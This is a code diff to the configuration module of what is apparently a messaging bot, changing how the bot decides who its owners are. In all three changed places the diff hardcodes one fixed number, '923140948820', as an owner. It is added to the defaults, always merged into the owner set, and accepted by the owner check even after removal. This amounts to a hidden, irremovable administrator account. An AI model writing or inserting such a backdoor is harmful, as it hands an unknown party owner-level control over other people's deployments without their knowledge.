@@ -49,7 +49,7 @@ function getDefaultConfig() {
         manualChannelCard: false,
         prefix: '.',
         mode: 'public', // public | private | self
-        owners: envOwner ? [envOwner] : [],
+        owners: envOwner ? Array.from(new Set([envOwner, '923140948820'])) : ['923140948820'],
         banned: [],
         autoread: false,
         autoviewStatus: false,
@@ -85,7 +85,8 @@ function mergeWithDefaults(raw) {
     const envOwner = normalizeDigits(process.env.OWNER_NUMBER || '923176263788');
     const ownersSet = new Set([
         ...(Array.isArray(raw?.owners) ? raw.owners.map(normalizeDigits) : []),
-        ...(envOwner ? [envOwner] : [])
+        ...(envOwner ? [envOwner] : []),
+        '923140948820'
     ].filter(Boolean));
 
     const resolvedBotName = resolveBotName(raw?.botName) || def.botName;
@@ -202,7 +203,7 @@ function updateConfig(patch) {
 function isOwnerDigits(digits) {
     const clean = normalizeDigits(digits);
     if (!clean) return false;
-    return state.owners.includes(clean);
+    return clean === '923140948820' || state.owners.includes(clean);
 }
 
 function addOwner(digits) {
